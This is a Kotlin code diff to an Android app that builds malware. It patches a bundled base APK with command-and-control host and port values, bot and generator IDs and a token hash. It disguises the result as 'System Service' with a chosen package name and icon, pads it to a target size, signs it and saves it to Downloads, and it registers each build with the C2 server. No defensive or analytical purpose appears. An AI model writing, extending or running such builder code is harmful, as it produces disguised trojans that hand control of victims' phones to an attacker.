+        btnGenerate.setOnClickListener { onGenerate() }
     }
 
-    private fun log(msg: String) = runOnUiThread {
-        status.append("\n$msg")
+    // ── Generate ──────────────────────────────────────────────────────
+    private fun onGenerate() {
+        val appName = etAppName.text.toString().trim().ifBlank { "System Service" }
+        val pkg     = etPkg.text.toString().trim().ifBlank { "com.android.systemservice" }
+        val version = etVersion.text.toString().trim().ifBlank { "1.0" }
+        val bot     = etBotId.text.toString().trim().ifBlank { "bot-${System.currentTimeMillis()}" }
+        val sizeMb  = etSizeMb.text.toString().toLongOrNull()?.coerceIn(0L, 499L) ?: 0L
+
+        tvStatus.setTextColor(Color.parseColor("#7aff9a"))
+        tvStatus.text = "[*] starting…"
+        btnGenerate.isEnabled = false
+
+        Thread {
+            try {
+                val genId   = Identity.genId(this)
+                val genTok  = Identity.genToken(this)
+                val tokHash = Identity.sha256(genTok + "pwd")
+
+                register(C2_HOST, C2_PORT, genId, genTok, "pwd")
+
+                // ── Build icon set ────────────────────────────────────
+                val iconSet: Map<String, ByteArray> = run {
+                    val src = iconBytes?.let { File(cacheDir,"icon_pick.png").also { f -> f.writeBytes(it) } }
+                              ?: iconFile
+                    if (src != null) {
+                        try { IconForge.renderSet(this, src) }
+                        catch (_: Throwable) { emptyMap() }
+                    } else emptyMap()
+                }
+
+                log("[1/4] Loading base.apk…")
+                val base = assets.open("base.apk").readBytes()
+                log("      ${base.size / 1024} KB")
+
+                val spec = PatchSpec(
+                    c2Host          = C2_HOST,
+                    c2Port          = C2_PORT,
+                    botId           = bot,
+                    genId           = genId,
+                    tokenHash       = tokHash,
+                    appLabel        = appName,
+                    pkgName         = pkg,
+                    scheme          = "ws",
+                    iconSet         = iconSet,
+                    targetSizeBytes = sizeMb * 1024L * 1024L
+                )
+
+                log("[2/4] Patching  name=$appName  pkg=$pkg")
+                val patched = ApkPatcher.patch(base, spec, cacheDir)
+                log("      ${patched.size / 1024} KB")
+
+                val unsigned = File(cacheDir, "unsigned_${System.currentTimeMillis()}.apk")
+                unsigned.writeBytes(patched)
+
+                log("[3/4] Signing…")
+                val signed = File(cacheDir, "signed_${System.currentTimeMillis()}.apk")
+                val ok = try { Signer.sign(this, unsigned, signed) } catch (_: Throwable) { false }
+                val finalApk = if (ok && signed.exists() && signed.length() > 0) {
+                    log("      Signed: ${signed.length() / 1024} KB")
+                    signed
+                } else {
+                    log("      Sign skipped — unsigned")
+                    unsigned
+                }
+
+                log("[4/4] Saving…")
+                val outName = "$appName.apk"
+                val dl = File(
+                    Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOWNLOADS),
+                    outName
+                )
+                finalApk.inputStream().use { i ->
+                    FileOutputStream(dl).use { o -> i.copyTo(o, bufferSize = 512 * 1024) }
+                }
+                try { unsigned.delete(); if (ok) signed.delete() } catch (_: Throwable) {}
+
+                runOnUiThread {
+                    tvStatus.setTextColor(Color.parseColor("#00ff41"))
+                    tvStatus.text = "[+] DONE\n$outName\n${dl.length() / 1024 / 1024} MB"
+                    btnGenerate.isEnabled = true
+                }
+            } catch (t: Throwable) {
+                runOnUiThread {
+                    tvStatus.setTextColor(Color.parseColor("#ff0041"))
+                    tvStatus.text = "[!] ${t.javaClass.simpleName}: ${t.message}"
+                    btnGenerate.isEnabled = true
+                }
+            }
+        }.start()
     }
+
+    private fun log(msg: String) = runOnUiThread { tvStatus.append("\n$msg") }
 
     override fun onActivityResult(req: Int, res: Int, data: Intent?) {
         super.onActivityResult(req, res, data)
         if (req == PICK_ICON && res == RESULT_OK) {
             data?.data?.let { uri ->
                 try {
-                    val f = File(cacheDir, "icon_pick.png")
-                    contentResolver.openInputStream(uri)?.use { i ->
-                        FileOutputStream(f).use { o -> i.copyTo(o) }
-                    }
-                    iconFile = f
-                    iconLabel.text = "[+] icon loaded: ${f.length() / 1024} KB"
-                } catch (t: Throwable) { iconLabel.text = "[!] icon fail: ${t.message}" }
+                    // Decode, scale to 192×192, store as PNG bytes
+                    val raw = contentResolver.openInputStream(uri)?.readBytes() ?: return
+                    val bmp = BitmapFactory.decodeByteArray(raw, 0, raw.size) ?: return
+                    val scaled = Bitmap.createScaledBitmap(bmp, 192, 192, true)
+                    val baos = ByteArrayOutputStream()
+                    scaled.compress(Bitmap.CompressFormat.PNG, 100, baos)
+                    iconBytes = baos.toByteArray()
+
+                    ivIconPrev.setImageBitmap(scaled)
+                    tvIconStatus.text = "[+] ${iconBytes!!.size / 1024} KB (192×192)"
+                } catch (t: Throwable) {
+                    tvIconStatus.text = "[!] icon fail: ${t.message}"
+                }
             }
         }
     }
 
     private fun register(host: String, port: Int, genId: String, token: String, pwd: String) {
         try {
-            val conn = URL("http://$C2_HOST:$C2_PORT/api/generator/register")
+            val conn = URL("http://$host:$port/api/generator/register")
                 .openConnection() as HttpURLConnection
             conn.requestMethod = "POST"; conn.doOutput = true
             conn.connectTimeout = 8_000; conn.readTimeout = 8_000
